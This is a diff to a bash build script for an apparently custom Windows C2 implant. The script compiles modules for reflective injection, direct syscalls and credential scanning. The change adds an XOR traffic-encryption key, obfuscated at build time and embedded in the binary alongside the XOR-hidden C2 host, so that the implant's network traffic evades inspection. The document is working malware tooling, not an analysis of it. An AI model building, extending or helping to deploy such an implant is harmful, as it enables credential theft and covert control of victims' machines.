@@ -25,10 +25,12 @@ set +a
 
 : "${C2_HOST:?C2_HOST missing from .env}"
 C2_PORT="${C2_PORT:-4444}"
+FS_TRAFFIC_KEY="${FS_TRAFFIC_KEY:-}"
 
 # Tolerate a .env edited on Windows (CRLF line endings).
 C2_HOST="${C2_HOST%$'\r'}"
 C2_PORT="${C2_PORT%$'\r'}"
+FS_TRAFFIC_KEY="${FS_TRAFFIC_KEY%$'\r'}"
 
 if [[ ! "$C2_PORT" =~ ^[0-9]+$ ]] || (( C2_PORT < 1 || C2_PORT > 65535 )); then
     echo "[!] invalid C2_PORT in .env: $C2_PORT" >&2
@@ -49,6 +51,7 @@ SRC=(
     implant/src/modules/whiterose/wr_syscall.c
     implant/src/modules/whiterose/wr_syscall_stub.S
     implant/src/modules/loot/credscan.c
+    common/src/xor.c
 )
 INC=(
     -Iimplant/include
@@ -58,6 +61,7 @@ INC=(
     -Iimplant/src/modules/config
     -Iimplant/src/modules/injection
     -Iimplant/src/modules/whiterose
+    -Icommon/include
 )
 LIBS=(-lws2_32 -ladvapi32 -luser32 -lshell32 -lntdll)
 
@@ -74,9 +78,18 @@ STRICT_CFLAGS=(
 # appears in clear text in the binary. The implant decodes it at runtime.
 C2_HOST_ENC="$(python3 -c 'import sys; print("".join(chr(ord(c) ^ 0x5A) for c in sys.argv[1]))' "$C2_HOST")"
 
-CFG=(-DFS_C2_HOST_ENC="\"${C2_HOST_ENC}\"" -DFS_C2_PORT="${C2_PORT}")
+# The traffic XOR key is embedded the same way; empty means no encryption.
+FS_TRAFFIC_KEY_ENC="$(python3 -c 'import sys; print("".join(chr(ord(c) ^ 0x5A) for c in sys.argv[1]))' "$FS_TRAFFIC_KEY")"
+
+CFG=(-DFS_C2_HOST_ENC="\"${C2_HOST_ENC}\"" -DFS_C2_PORT="${C2_PORT}" \
+     -DFS_TRAFFIC_KEY_ENC="\"${FS_TRAFFIC_KEY_ENC}\"")
 
 echo "[*] embedded C2: ${C2_HOST}:${C2_PORT}"
+if [[ -n "$FS_TRAFFIC_KEY" ]]; then
+    echo "[*] traffic XOR key embedded (encryption ON)"
+else
+    echo "[*] no traffic XOR key (plaintext)"
+fi
 
 # Generate the reflective-loader stub blob before compiling (injection.c
 # includes the generated reflective_stub_blob.h).
